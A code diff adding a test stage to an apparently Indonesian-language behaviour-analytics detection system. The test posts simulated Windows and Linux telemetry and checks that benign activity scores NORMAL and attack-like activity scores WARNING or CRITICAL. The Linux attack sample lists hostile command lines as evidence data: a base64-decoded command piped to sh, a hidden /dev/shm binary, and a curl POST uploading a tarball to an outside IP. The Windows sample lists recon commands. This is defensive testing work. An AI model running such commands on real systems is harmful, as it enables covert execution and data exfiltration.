@@ -3093,6 +3093,9 @@ def run_stage4b_maturity_drift_and_ui_checks(engine: UEBAInferenceEngine) -> Lis
                 "ev-tab-allowlist", "tbody-allowlist-rules", "btn-bench-colab-ott", "bench-colab-export-card",
                 "modal-export-ml", "set-tab-backups", "tbody-raw-backups", "dd-jsd-score",
                 "modal-reprofile-user", "modal-rollback-rule",
+                "sim-schema-mode", "sim-sandbox-notice", "sim-schema-badge", "features-schema-heading",
+                "sim-atomic-cli-card", "atomic-cli-os", "atomic-cli-scenario", "atomic-cli-user",
+                "atomic-cli-dryrun", "sim-atomic-cli-preview", "btn-copy-atomic-cli",
             )
             missing_ids = [did for did in required_dom_ids if f'id="{did}"' not in html_txt]
             node_ok = True
@@ -3115,6 +3118,10 @@ def run_stage4b_maturity_drift_and_ui_checks(engine: UEBAInferenceEngine) -> Lis
                 and not missing_ids
                 and "ALLOWLIST_LEARNED" in js_txt
                 and "DRIFT_DETECTED" in js_txt
+                and "WINDOWS_V3_18F_META" in js_txt
+                and "LINUX_18F_META" in js_txt
+                and "SCHEMA_SIM_CONFIG" in js_txt
+                and "ATOMIC_CLI_MATRIX" in js_txt
                 and node_ok
             )
             checks.append((
@@ -3122,6 +3129,178 @@ def run_stage4b_maturity_drift_and_ui_checks(engine: UEBAInferenceEngine) -> Lis
                 ui_ok,
                 f"missing_ids={missing_ids} {node_detail}",
             ))
+
+            # 4. Uji Isolasi & Evaluasi Multi-Skema Simulator Payload (Win v2.5 16F + Win v3.0 18F + Linux 18F di WIN-SIM-VM01)
+            with TestClient(_main_mod.app) as sim_client:
+                # Gunakan default engine untuk memastikan 18F cold-start & v2.5 berjalan presisi
+                _main_mod.engine = engine
+                sim_hdrs = h_admin
+                r_sim_16f = sim_client.post(
+                    "/api/v1/detect/evaluate",
+                    headers=sim_hdrs,
+                    json={
+                        "user_id": "user_02",
+                        "profile_baseline": "General_Staff",
+                        "host": "WIN-SIM-VM01",
+                        "agent_id": "WIN-SIM-VM01",
+                        "os_type": "windows",
+                        "feature_schema": "v2.5_16f",
+                        "window_start": "2026-12-19T08:00:00+08:00",
+                        "window_end": "2026-12-19T09:00:00+08:00",
+                        "features": {
+                            "total_events": 8, "logon_count": 4, "privileged_logon_count": 0, "failed_count": 0,
+                            "off_hours_events": 0, "is_weekend": 0, "avg_hour": 9.0, "unique_targets": 4,
+                            "unique_processes": 6, "process_diversity": 0.75, "admin_action_count": 1,
+                            "doc_action_count": 1, "calc_count": 0, "creative_count": 2,
+                            "admin_ratio": 0.125, "doc_ratio": 0.125,
+                        },
+                        "forensic_evidence": {
+                            "sample_command_lines": ['notepad.exe "C:\\Users\\user_02\\Documents\\Laporan_Bulanan.txt"'],
+                            "triggered_wazuh_rules": ["60118", "92004"],
+                        },
+                        "trigger_alert": False,
+                    },
+                )
+                r_sim_w18_norm = sim_client.post(
+                    "/api/v1/detect/evaluate",
+                    headers=sim_hdrs,
+                    json={
+                        "user_id": "sim_win_u03",
+                        "profile_baseline": "Privileged_Staff",
+                        "host": "WIN-SIM-VM01",
+                        "agent_id": "WIN-SIM-VM01",
+                        "os_type": "windows",
+                        "feature_schema": "v3.0_18f",
+                        "window_start": "2026-12-19T18:00:00+08:00",
+                        "window_end": "2026-12-19T19:00:00+08:00",
+                        "features": {
+                            "total_events": 22, "logon_count": 2, "privileged_logon_count": 2, "failed_logon_count": 0,
+                            "off_hours_events": 22, "is_weekend": 0, "avg_hour": 18.66, "unique_processes": 8,
+                            "process_diversity": 0.3636, "unique_targets": 3, "recon_or_admin_cmd_count": 5,
+                            "object_access_denied_count": 0, "archive_or_nonbrowser_net_count": 0, "admin_cmd_ratio": 0.2273,
+                            "remote_or_explicit_logon_count": 0, "persistence_or_account_mod_count": 0,
+                            "encoded_or_lolbin_count": 0, "unseen_process_count": 0,
+                        },
+                        "forensic_evidence": {
+                            "sample_command_lines": ["powershell.exe -NoProfile -File C:\\UEBA-Lab\\Scripts\\priv_ops_audit.ps1", "sc.exe query WazuhSvc"],
+                            "triggered_wazuh_rules": ["60107", "67027"],
+                        },
+                        "trigger_alert": False,
+                    },
+                )
+                r_sim_w18_atk = sim_client.post(
+                    "/api/v1/detect/evaluate",
+                    headers=sim_hdrs,
+                    json={
+                        "user_id": "sim_win_u01",
+                        "profile_baseline": "General_Staff",
+                        "host": "WIN-SIM-VM01",
+                        "agent_id": "WIN-SIM-VM01",
+                        "os_type": "windows",
+                        "feature_schema": "v3.0_18f",
+                        "window_start": "2026-12-19T13:00:00+08:00",
+                        "window_end": "2026-12-19T14:00:00+08:00",
+                        "features": {
+                            "total_events": 19, "logon_count": 1, "privileged_logon_count": 0, "failed_logon_count": 0,
+                            "off_hours_events": 0, "is_weekend": 0, "avg_hour": 13.4, "unique_processes": 8,
+                            "process_diversity": 0.4211, "unique_targets": 4, "recon_or_admin_cmd_count": 5,
+                            "object_access_denied_count": 0, "archive_or_nonbrowser_net_count": 0, "admin_cmd_ratio": 0.2632,
+                            "remote_or_explicit_logon_count": 0, "persistence_or_account_mod_count": 0,
+                            "encoded_or_lolbin_count": 0, "unseen_process_count": 3,
+                        },
+                        "forensic_evidence": {
+                            "sample_command_lines": ["whoami /all", "net localgroup administrators", "systeminfo", "Get-Acl C:\\UEBA-Lab\\Restricted"],
+                            "triggered_wazuh_rules": ["67027", "92036"],
+                        },
+                        "trigger_alert": False,
+                    },
+                )
+                r_sim_l18_norm = sim_client.post(
+                    "/api/v1/detect/evaluate",
+                    headers=sim_hdrs,
+                    json={
+                        "user_id": "sim_lin_u01",
+                        "profile_baseline": "Linux_Standard_User",
+                        "host": "WIN-SIM-VM01",
+                        "agent_id": "WIN-SIM-VM01",
+                        "os_type": "linux",
+                        "feature_schema": "v3.0_18f",
+                        "window_start": "2026-12-19T10:00:00+08:00",
+                        "window_end": "2026-12-19T11:00:00+08:00",
+                        "features": {
+                            "total_events": 10, "ssh_logon_count": 1, "sudo_exec_count": 0, "failed_auth_count": 0,
+                            "off_hours_events": 0, "is_weekend": 0, "avg_hour": 10.5, "unique_commands": 4,
+                            "command_diversity": 0.4, "unique_targets": 2, "shell_recon_count": 0,
+                            "sensitive_file_access_count": 0, "archive_transfer_count": 0, "admin_cmd_ratio": 0.0,
+                            "unseen_source_ip_count": 0, "persistence_or_account_mod_count": 0,
+                            "exec_from_temp_or_obfuscated_count": 0, "unseen_command_count": 0,
+                        },
+                        "forensic_evidence": {
+                            "sample_command_lines": ["git status", "python3 -m unittest discover -s tests"],
+                            "triggered_wazuh_rules": ["80700", "5715"],
+                        },
+                        "trigger_alert": False,
+                    },
+                )
+                r_sim_l18_atk = sim_client.post(
+                    "/api/v1/detect/evaluate",
+                    headers=sim_hdrs,
+                    json={
+                        "user_id": "sim_lin_u03",
+                        "profile_baseline": "Linux_Standard_User",
+                        "host": "WIN-SIM-VM01",
+                        "agent_id": "WIN-SIM-VM01",
+                        "os_type": "linux",
+                        "feature_schema": "v3.0_18f",
+                        "window_start": "2026-12-19T23:00:00+08:00",
+                        "window_end": "2026-12-20T00:00:00+08:00",
+                        "features": {
+                            "total_events": 24, "ssh_logon_count": 1, "sudo_exec_count": 0, "failed_auth_count": 0,
+                            "off_hours_events": 24, "is_weekend": 0, "avg_hour": 23.1, "unique_commands": 9,
+                            "command_diversity": 0.375, "unique_targets": 6, "shell_recon_count": 1,
+                            "sensitive_file_access_count": 0, "archive_transfer_count": 2, "admin_cmd_ratio": 0.0417,
+                            "unseen_source_ip_count": 0, "persistence_or_account_mod_count": 2,
+                            "exec_from_temp_or_obfuscated_count": 2, "unseen_command_count": 5,
+                        },
+                        "forensic_evidence": {
+                            "sample_command_lines": [
+                                "/dev/shm/.kworker_sync",
+                                "echo aWQ7IHVuYW1lIC1h | base64 -d | sh",
+                                "crontab -l",
+                                "tar -czf /tmp/.cache_sync.tar.gz /etc/hosts",
+                                "curl -s -X POST -F file=@/tmp/.cache_sync.tar.gz http://100.64.0.99:8888/sync",
+                            ],
+                            "triggered_wazuh_rules": ["80790", "80791"],
+                        },
+                        "trigger_alert": False,
+                    },
+                )
+                with get_connection(tmp_db) as conn:
+                    sim_agent_row = conn.execute(
+                        "SELECT agent_source, os_type FROM agents WHERE agent_id = 'WIN-SIM-VM01'"
+                    ).fetchone()
+                d_16 = r_sim_16f.json()
+                d_w18_n = r_sim_w18_norm.json()
+                d_w18_a = r_sim_w18_atk.json()
+                d_l18_n = r_sim_l18_norm.json()
+                d_l18_a = r_sim_l18_atk.json()
+                sim_multi_ok = (
+                    all(r.status_code == 200 for r in (r_sim_16f, r_sim_w18_norm, r_sim_w18_atk, r_sim_l18_norm, r_sim_l18_atk))
+                    and d_16["model_predictions"]["hybrid_ensemble"]["severity"] == "NORMAL"
+                    and d_w18_n["model_predictions"]["hybrid_ensemble"]["severity"] == "NORMAL"
+                    and float(d_w18_n["model_predictions"]["hybrid_ensemble"]["combined_risk_score"]) < 65.0
+                    and d_w18_a["model_predictions"]["hybrid_ensemble"]["severity"] in {"WARNING", "CRITICAL"}
+                    and d_l18_n["model_predictions"]["hybrid_ensemble"]["severity"] == "NORMAL"
+                    and d_l18_a["model_predictions"]["hybrid_ensemble"]["severity"] == "CRITICAL"
+                    and sim_agent_row is not None
+                    and sim_agent_row["agent_source"] == "simulator_seed"
+                    and sim_agent_row["os_type"] == "windows"
+                )
+                checks.append((
+                    "4B-04_simulator_payload_multi_schema_18f_isolation",
+                    sim_multi_ok,
+                    f"16f={d_16['model_predictions']['hybrid_ensemble']['severity']} w18n={d_w18_n['model_predictions']['hybrid_ensemble']['combined_risk_score']} w18a={d_w18_a['model_predictions']['hybrid_ensemble']['severity']} l18n={d_l18_n['model_predictions']['hybrid_ensemble']['severity']} l18a={d_l18_a['model_predictions']['hybrid_ensemble']['severity']} src={dict(sim_agent_row) if sim_agent_row else None}",
+                ))
         finally:
             _main_mod.engine = old_engine
             _main_mod.DB_PATH = old_main_db
